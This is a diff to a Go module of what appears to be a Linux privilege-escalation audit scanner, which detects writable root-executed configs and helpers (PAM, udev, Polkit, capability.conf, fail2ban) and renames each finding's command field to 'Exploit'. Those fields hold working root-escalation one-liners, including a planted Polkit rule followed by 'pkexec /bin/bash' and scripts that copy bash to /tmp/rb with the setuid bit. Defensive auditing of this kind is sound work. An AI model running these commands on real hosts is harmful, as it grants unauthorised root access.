@@ -1,13 +1,13 @@
-// Package writableconfigs implements check T-20.
+// Package writableconfigs implements check T-18.
 //
 // It sweeps critical root-execution configuration files and drop-in directories
-// outside T-07..T-11/T-17/T-23 (sudoers writability, PAM configs and pam_exec.so
+// outside T-07..T-11/T-16/T-20 (sudoers writability, PAM configs and pam_exec.so
 // helpers, /etc/security, Polkit rules, udev rules and RUN+= helpers, kernel
 // module load hooks, APT/DNF/YUM hooks, logrotate, sysctl persistence, systemd
 // manager configuration, and GRUB boot configs), and audits dangerous PAM
 // capability grants in /etc/security/capability.conf.
 //
-// Documentation: docs/T-20-writable-critical-configs.md
+// Documentation: docs/T-18-writable-critical-configs.md
 package writableconfigs
 
 import (
@@ -440,6 +440,9 @@ func scan(t probe.Target) (bool, string) {
 	// 6. Part B: Dangerous PAM capability grants in /etc/security/capability.conf.
 	findings = append(findings, scanCapabilityConf(t)...)
 
+	// 7. fail2ban action hooks (actionban runs as root on a ban).
+	findings = append(findings, scanFail2ban(t, reportedDirActor)...)
+
 	sort.Slice(findings, func(i, j int) bool {
 		if findings[i].Path != findings[j].Path {
 			return findings[i].Path < findings[j].Path
@@ -473,7 +476,7 @@ func checkEtcRoot(t probe.Target, reportedDirActor map[string]string) []probe.Fi
 	if !ok {
 		return nil
 	}
-	f.Command = cmd
+	f.Exploit = cmd
 	reportedDirActor["/etc"] = f.Actor
 	return []probe.Finding{f}
 }
@@ -493,7 +496,7 @@ func scanDropInDir(t probe.Target, dir configDir, reportedDirActor map[string]st
 	if dir.trust == probe.TrustNone {
 		if f, ok := t.CanCreateIn(dir.path, "root", dir.dirEffect); ok {
 			if !dir.polkit || !isPolkitDaemonOnly(t, f.Actor) {
-				f.Command = dir.dirCmd
+				f.Exploit = dir.dirCmd
 				f.Sev = dir.sev
 				reportedDirActor[dir.path] = f.Actor
 				findings = append(findings, f)
@@ -536,7 +539,7 @@ func scanPolkitLocalAuthority(t probe.Target, reportedDirActor map[string]string
 	if f, ok := t.CanCreateIn(polkitLADir, "root",
 		"plant a Polkit localauthority (.pkla) directory/policy in /etc/polkit-1/localauthority granting passwordless root via pkexec"); ok {
 		if !isPolkitDaemonOnly(t, f.Actor) {
-			f.Command = `mkdir -p /etc/polkit-1/localauthority/90-mandatory.d && printf '[pwn]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultInactive=yes\nResultActive=yes\n' > /etc/polkit-1/localauthority/90-mandatory.d/99-pwn.pkla   # then: pkexec /bin/bash`
+			f.Exploit = `mkdir -p /etc/polkit-1/localauthority/90-mandatory.d && printf '[pwn]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultInactive=yes\nResultActive=yes\n' > /etc/polkit-1/localauthority/90-mandatory.d/99-pwn.pkla   # then: pkexec /bin/bash`
 			reportedDirActor[polkitLADir] = f.Actor
 			findings = append(findings, f)
 		}
@@ -571,7 +574,7 @@ func scanPolkitLocalAuthority(t probe.Target, reportedDirActor map[string]string
 		if f, ok := t.CanCreateIn(childPath, "root",
 			"plant a Polkit localauthority (.pkla) rule in "+childPath+" granting passwordless root via pkexec"); ok {
 			if !isPolkitDaemonOnly(t, f.Actor) {
-				f.Command = fmt.Sprintf(`printf '[pwn]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultInactive=yes\nResultActive=yes\n' > %s/99-pwn.pkla   # then: pkexec /bin/bash`, childPath)
+				f.Exploit = fmt.Sprintf(`printf '[pwn]\nIdentity=unix-user:*\nAction=*\nResultAny=yes\nResultInactive=yes\nResultActive=yes\n' > %s/99-pwn.pkla   # then: pkexec /bin/bash`, childPath)
 				parentActor, parentReported := reportedDirActor[polkitLADir]
 				reportedDirActor[childPath] = f.Actor
 				if !parentReported || !actorCovers(parentActor, f.Actor) {
@@ -614,7 +617,7 @@ func checkSingleFile(t probe.Target, cf configFile, polkit bool, reportedDirActo
 		if parentReported && actorCovers(parentActor, f.Actor) {
 			return nil
 		}
-		f.Command = cf.writeCmd(cf.path)
+		f.Exploit = cf.writeCmd(cf.path)
 		f.Sev = cf.sev
 		return []probe.Finding{f}
 	}
@@ -634,7 +637,7 @@ func checkSingleFile(t probe.Target, cf configFile, polkit bool, reportedDirActo
 		if polkit && isPolkitDaemonOnly(t, rf.Actor) {
 			return nil
 		}
-		rf.Command = fmt.Sprintf("cp %s /tmp/cfg.tmp && mv %s %s.bak && mv /tmp/cfg.tmp %s   # %s",
+		rf.Exploit = fmt.Sprintf("cp %s /tmp/cfg.tmp && mv %s %s.bak && mv /tmp/cfg.tmp %s   # %s",
 			cf.path, cf.path, cf.path, cf.path, cf.replaceHint)
 		rf.Sev = cf.sev
 		return []probe.Finding{rf}
@@ -675,6 +678,9 @@ func isPolkitDaemonOnly(t probe.Target, actor string) bool {
 type helperRef struct {
 	target string
 	source string
+	// viaInterp: the config runs target as a script operand of an interpreter
+	// (RUN+="/bin/sh /x", pam_exec.so /bin/sh /x), so it needs no #! line.
+	viaInterp bool
 }
 
 // scanPamExecHelpers parses /etc/pam.conf and /etc/pam.d/* for pam_exec.so lines
@@ -689,10 +695,11 @@ func scanPamExecHelpers(t probe.Target, reportedDirActor map[string]string) []pr
 		if err != nil {
 			continue
 		}
-		for _, target := range extractPamExecTargets(body) {
+		targets, interp := extractPamExec(body)
+		for _, target := range targets {
 			if !seen[target] {
 				seen[target] = true
-				refs = append(refs, helperRef{target: target, source: pf})
+				refs = append(refs, helperRef{target: target, source: pf, viaInterp: interp[target]})
 			}
 		}
 	}
@@ -704,7 +711,7 @@ func scanPamExecHelpers(t probe.Target, reportedDirActor map[string]string) []pr
 			"replace the pam_exec.so helper executed as root by PAM ("+ref.source+")",
 			"holds missing pam_exec.so helper "+ref.target+" referenced by "+ref.source+", allowing creation of a root-executed script",
 			"trigger PAM service (e.g. ssh/su/login), then: /tmp/rb -p",
-			reportedDirActor,
+			ref.viaInterp, reportedDirActor,
 		)...)
 	}
 	return findings
@@ -747,7 +754,14 @@ func pamCapLoadedBy(t probe.Target) string {
 // extractPamExecTargets returns absolute executable/script paths invoked by
 // pam_exec.so directives in a PAM configuration file.
 func extractPamExecTargets(content string) []string {
-	var out []string
+	out, _ := extractPamExec(content)
+	return out
+}
+
+// extractPamExec is extractPamExecTargets plus the set of targets passed as a
+// script operand to an interpreter (pam_exec.so /bin/sh /x): those need no #!.
+func extractPamExec(content string) (out []string, interp map[string]bool) {
+	interp = map[string]bool{}
 	seen := map[string]bool{}
 	add := func(p string) {
 		if strings.HasPrefix(p, "/") && !isVirtualPath(p) && !seen[p] {
@@ -793,10 +807,11 @@ func extractPamExecTargets(content string) []string {
 		if interpreters[path.Base(prog)] {
 			if script := firstScriptOperand(args[cmdIdx+1:]); script != "" {
 				add(script)
+				interp[script] = true
 			}
 		}
 	}
-	return out
+	return out, interp
 }
 
 // tokenizeRespectingBrackets splits whitespace-separated tokens while keeping a
@@ -868,10 +883,11 @@ func scanUdevRunHelpers(t probe.Target, reportedDirActor map[string]string) []pr
 			if err != nil {
 				continue
 			}
-			for _, target := range extractUdevRunTargets(body) {
+			targets, interp := extractUdevRun(body)
+			for _, target := range targets {
 				if !seenTarget[target] {
 					seenTarget[target] = true
-					refs = append(refs, helperRef{target: target, source: ruleFile})
+					refs = append(refs, helperRef{target: target, source: ruleFile, viaInterp: interp[target]})
 				}
 			}
 		}
@@ -884,7 +900,7 @@ func scanUdevRunHelpers(t probe.Target, reportedDirActor map[string]string) []pr
 			"replace the udev RUN+= helper executed as root by systemd-udevd ("+ref.source+")",
 			"holds missing udev RUN+= helper "+ref.target+" referenced by "+ref.source+", allowing creation of a root-executed script",
 			"runs as root on matching udev event, then: /tmp/rb -p",
-			reportedDirActor,
+			ref.viaInterp, reportedDirActor,
 		)...)
 	}
 	return findings
@@ -893,7 +909,14 @@ func scanUdevRunHelpers(t probe.Target, reportedDirActor map[string]string) []pr
 // extractUdevRunTargets parses udev rules for RUN+="...", RUN+='...', RUN="...",
 // RUN='...', and RUN{program}+="..." external program invocations.
 func extractUdevRunTargets(content string) []string {
-	var out []string
+	out, _ := extractUdevRun(content)
+	return out
+}
+
+// extractUdevRun is extractUdevRunTargets plus the set of targets passed as a
+// script operand to an interpreter (RUN+="/bin/sh /x"): those need no #!.
+func extractUdevRun(content string) (out []string, interp map[string]bool) {
+	interp = map[string]bool{}
 	seen := map[string]bool{}
 	add := func(p string) {
 		if strings.HasPrefix(p, "/") && !strings.ContainsAny(p, "$%") && !isVirtualPath(p) && !seen[p] {
@@ -920,11 +943,12 @@ func extractUdevRunTargets(content string) []string {
 			if interpreters[path.Base(prog)] {
 				if script := firstScriptOperand(fields[1:]); script != "" {
 					add(script)
+					interp[script] = true
 				}
 			}
 		}
 	}
-	return out
+	return out, interp
 }
 
 // findUdevRunValues extracts the quoted command string from every RUN+= / RUN= /
@@ -996,26 +1020,40 @@ func readQuoted(s string, quote byte) (string, int) {
 func checkHelperTarget(
 	t probe.Target,
 	target, writeEffect, replaceEffect, missingDirEffect, runComment string,
-	reportedDirActor map[string]string,
+	viaInterp bool, reportedDirActor map[string]string,
 ) []probe.Finding {
 	parentDir := path.Dir(target)
 	parentActor, parentReported := reportedDirActor[parentDir]
 
 	perm, exists, _ := t.StatFile(target)
 	if exists {
+		appendOnly, aoKnown := appendOnlyProbe(t, target)
 		if f, writable := t.Writable(perm, writeEffect); writable {
 			if parentReported && actorCovers(parentActor, f.Actor) {
 				return nil
 			}
-			f.Command = fmt.Sprintf(`printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
+			if aoKnown && appendOnly {
+				// chattr +a: the actor can append but cannot truncate/overwrite the
+				// file. Appending lines to a root-run SCRIPT is still code execution
+				// (via >>); appending to a compiled program is inert; an unreadable
+				// target cannot be confirmed as a script, so report it unconfirmed.
+				return appendOnlyHelperFinding(t, f, target, runComment, viaInterp)
+			}
+			f.Exploit = fmt.Sprintf(`printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
 				target, target, runComment)
 			return []probe.Finding{f}
 		}
 		if parentReported {
 			return nil
 		}
+		if aoKnown && appendOnly {
+			// An append-only file cannot be renamed or deleted, so the writable-parent
+			// "replace the file" path does not work (VM-verified: rename refused under
+			// +a). Suppress to avoid a false positive.
+			return nil
+		}
 		if rf, replaceable := t.ReplaceableFor(target, "root", replaceEffect); replaceable {
-			rf.Command = fmt.Sprintf(`mv %s %s.orig && printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
+			rf.Exploit = fmt.Sprintf(`mv %s %s.orig && printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
 				target, target, target, target, runComment)
 			return []probe.Finding{rf}
 		}
@@ -1026,12 +1064,42 @@ func checkHelperTarget(
 	// lets an attacker create it from scratch.
 	if !t.Exists(target) && !parentReported {
 		if df, creatable := t.CanCreateIn(parentDir, "root", missingDirEffect); creatable {
-			df.Command = fmt.Sprintf(`printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
+			df.Exploit = fmt.Sprintf(`printf '#!/bin/sh\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' > %s && chmod +x %s   # %s`,
 				target, target, runComment)
 			return []probe.Finding{df}
 		}
 	}
 	return nil
+}
+
+// appendOnlyHelperFinding adjusts a writable finding for an append-only (chattr
+// +a) helper target. f is the writable finding t.Writable already produced (actor,
+// gains, effect). The actor can only append:
+//   - a readable script (#! shebang): a real path, append the payload with >>;
+//   - a target the config runs as an interpreter's script operand (viaInterp, e.g.
+//     RUN+="/bin/sh /x"): the interpreter runs its lines with or without a #!, so
+//     an appended line runs as root (VM-verified, Ubuntu 16.04) - a real path;
+//   - a readable non-script run directly (e.g. an ELF): appending is inert, suppress;
+//   - an unreadable target: cannot confirm it is a script, report LOW unconfirmed.
+func appendOnlyHelperFinding(t probe.Target, f probe.Finding, target, runComment string, viaInterp bool) []probe.Finding {
+	body, err := t.Read(target)
+	if err != nil {
+		f.Evidence += " (append-only, chattr +a; not readable to confirm it is a script - unconfirmed)"
+		f.Exploit = fmt.Sprintf(`printf 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' >> %s   # append-only, if a shell script: %s`, target, runComment)
+		f.Sev = probe.SevLow
+		return []probe.Finding{f}
+	}
+	if viaInterp && !hasShebang(body) {
+		f.Evidence += " (append-only, chattr +a: can append but not overwrite; run as an interpreter's script operand, so no #! line is needed)"
+		f.Exploit = fmt.Sprintf(`printf '\ncp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' >> %s   # the interpreter runs the appended line; %s`, target, runComment)
+		return []probe.Finding{f}
+	}
+	if !hasShebang(body) {
+		return nil // appending bytes to a compiled program run directly does not execute them
+	}
+	f.Evidence += " (append-only, chattr +a: can append but not overwrite)"
+	f.Exploit = fmt.Sprintf(`printf 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb\n' >> %s   # appended line runs when the script does; %s`, target, runComment)
+	return []probe.Finding{f}
 }
 
 func firstScriptOperand(args []string) string {
@@ -1235,7 +1303,9 @@ func scanCapabilityConf(t probe.Target) []probe.Finding {
 					Actor:    actor,
 					Gains:    gains,
 					Effect:   rule.effect,
-					Command:  rule.cmd,
+					Command:  "remove the " + c.raw + " grant for " + subj + " from " + capabilityConfPath,
+					Confirm:  "grep -n " + probe.ShellQuote(subj) + " " + capabilityConfPath + "   # the grant line; pam_cap.so must be loaded",
+					Exploit:  rule.cmd,
 					Sev:      sev,
 				})
 			}
